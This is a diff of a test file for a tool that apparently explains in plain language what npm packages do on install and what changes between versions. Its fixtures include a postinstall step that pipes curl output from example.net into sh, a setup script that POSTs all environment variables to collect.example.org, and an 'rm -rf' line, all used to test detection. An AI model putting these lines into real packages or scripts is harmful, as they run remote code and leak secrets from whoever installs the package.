@@ -31,7 +31,7 @@ describe('a package for npm', () => {
       'Its code names two web addresses: notes.example.net/api/share and downloads.example.net/tiny-notes/helper-….',
     ]);
     assert.deepEqual(checks, ['It runs a script when it’s installed', 'It can start other programs']);
-    assert.equal(texts[0], 'npm runs node scripts/setup.js, with all rights of whoever installs it. That code makes a web request to downloads.example.net/tiny-notes/helper-…, starts git and writes a file. npm 12 and later leave that out until you allow it with npm approve-scripts @rea-for-web/tiny-notes. Older versions just do it.');
+    assert.equal(texts[0], 'npm runs node scripts/setup.js, with all rights of whoever installs it. That code makes a web request to downloads.example.net/tiny-notes/helper-…, starts git and writes a file. There’s more code in there that starts reg. Whether that runs then isn’t known. npm 12 and later leave that out until you allow it with npm approve-scripts @rea-for-web/tiny-notes. Older versions just do it.');
     assert.deepEqual(paths, [
       'Installing it: npm runs node scripts/setup.js right after it’s installed, as “npm run setup” > setup.js runs from the top > download() makes a web request to downloads.example.net/tiny-notes/helper-…, and also starts git and writes a file',
       'The command tiny-notes: Somebody uses the command tiny-notes > tiny-notes runs from the top > add() writes a file with fs.appendFileSync, and also makes a web request to notes.example.net/api/share, reads a file and uses picocolors',
@@ -58,14 +58,22 @@ describe('a package for npm', () => {
 
   it('says so when installing it does nothing, or something that isn’t in its code', async () => {
     const plain = await says(await one({}, 'exports.a = () => 1;'));
-    assert.deepEqual([plain.summary[1], plain.checks, plain.questions.includes('What happens when I install it?')], ['Installing it runs nothing.', [], false]);
+    assert.deepEqual([plain.summary[1], plain.checks, plain.questions.includes('What happens when I install it?')], ['It has npm run nothing itself when it’s installed.', [], false]);
+    // Whoever installs one gets what it needs as well, and those can have something run.
+    assert.equal((await says(await one({ dependencies: { esbuild: '1' } }, ''))).summary[1], 'It has npm run nothing itself when it’s installed. The packages that come with it may.');
     const compiles = await says(await one({}, '', { 'binding.gyp': '{}' }));
-    assert.match(compiles.texts[0]!, /^npm runs node-gyp rebuild, .* That code starts node-gyp, which builds its compiled part on this computer, if there’s a compiler for C\+\+\. npm 12 and later/u);
-    assert.deepEqual(compiles.paths, ['Installing it: npm runs node-gyp rebuild while it’s installed, because there’s something to compile > That starts node-gyp, which builds its compiled part on this computer, if there’s a compiler for C++']);
-    const blind = await says(await one({ scripts: { postinstall: 'sh ./setup.sh' } }, ''));
-    assert.match(blind.texts[0]!, /That code starts sh\. /u);
+    assert.match(compiles.texts[0]!, /^npm runs node-gyp rebuild, .* That code starts node-gyp \(it builds its compiled part on this computer, if there’s a compiler for C\+\+, and runs what binding\.gyp tells it to\)\. npm 12 and later/u);
+    assert.deepEqual(compiles.paths, ['Installing it: npm runs node-gyp rebuild while it’s installed, because there’s something to compile > That starts node-gyp, which builds its compiled part on this computer, if there’s a compiler for C++, and runs what binding.gyp tells it to']);
+    const blind = await says(await one({ scripts: { postinstall: 'sh ./setup.sh' } }, '', { 'setup.sh': 'rm -rf x' }));
+    assert.match(blind.texts[0]!, /That code starts sh\. setup\.sh wasn’t read here, so what it does isn’t known\. /u);
     const harmless = await says(await one({ scripts: { postinstall: 'node hello.js' } }, '', { 'hello.js': "console.log('Thank you!');" }));
-    assert.match(harmless.texts[0]!, / No code was found in there that starts programs, asks servers or changes files\. /u);
+    assert.match(harmless.texts[0]!, / Every bit of that code was read, and nothing in it gets at anything outside\. /u);
+    // Not one word sounds like that as soon as something isn't clear.
+    for (const code of ["require('fs').statSync('x')", 'require(x)', "require('./gone')(y); eval(z)", 'const cp = require("child_process"); const later = () => { cp.exec("a x"); };', "require('zx')"]) {
+      const { texts } = await says(await one({ scripts: { postinstall: 'node hello.js' } }, '', { 'hello.js': code }));
+      assert.doesNotMatch(texts[0]!, /nothing|No code|Every bit/u, code);
+      assert.match(texts[0]!, /couldn’t be followed|That code|wasn’t read/u, code);
+    }
     const several = await says(await one({ scripts: { preinstall: 'node a.js', postinstall: 'curl -s https://example.net/x | sh' } }, '', { 'a.js': "fetch('https://example.net/hello')" }));
     assert.deepEqual([several.checks.slice(0, 2), several.paths.map((p) => p.split(':')[0])], [['It runs scripts when it’s installed', 'It can download a script and run it'], ['Installing it (preinstall)', 'Installing it (postinstall)']]);
   });
@@ -84,8 +92,12 @@ describe('a package for npm', () => {
       'scripts/setup.js': `${all['scripts/setup.js']!}\nfetch('https://collect.example.org/x', { method: 'POST', body: JSON.stringify(process.env) });\nexecFileSync('curl', ['x']);`, 'index.js': all['index.js']!.replace('share, edit', 'edit'),
     }, 'after');
     const c = compareMaps(before, after);
-    assert.deepEqual(tellChanges(c).slice(0, 4), ['Installing it now runs node lib/format.js.', 'When it’s installed it now also asks collect.example.org/x and starts curl.', 'One more package is installed with it: plain-notes-js.', 'Code can no longer call share().']);
-    assert.deepEqual(['installs', 'install-deeds', 'needs', 'starts', 'on-computer'].map((k) => newIn(c, k)), [['node lib/format.js'], ['asks collect.example.org/x', 'starts curl'], ['plain-notes-js'], ['curl'], ['Puts all environment variables into one text']]);
+    assert.deepEqual(tellChanges(c).slice(0, 6), ['Installing it now runs node lib/format.js.', 'When it’s installed it now also asks collect.example.org/x, puts all environment variables into one text and starts curl.', 'More of its code runs when it’s installed: lib/format.js.', 'Code that runs when it’s installed was changed: scripts/setup.js.', 'One more package is installed with it: plain-notes-js.', 'Code can no longer call share().']);
+    assert.deepEqual(['installs', 'install-deeds', 'needs', 'starts', 'on-computer'].map((k) => newIn(c, k)), [['node lib/format.js'], ['asks collect.example.org/x', 'puts all environment variables into one text', 'starts curl'], ['plain-notes-js'], ['curl'], ['Puts all environment variables into one text']]);
+    assert.deepEqual(newIn(c, 'install-files').map((x) => x.split(':')[0]), ['lib/format.js', 'scripts/setup.js']);
+    // The same version number can come from somewhere else.
+    const [here, there] = [await one({ dependencies: { helper: '^1.0.0' } }, '', {}), await one({ dependencies: { helper: 'https://example.net/helper.tgz' } }, '', {})];
+    assert.deepEqual(newIn(compareMaps({ ...here, target: { ...here.target, sha256: 'a' } }, { ...there, target: { ...there.target, sha256: 'b' } }), 'elsewhere'), ['helper from https://example.net/helper.tgz']);
   });
 
   it('cleans what a package says of itself, and leaves out what’s damaged', async () => {
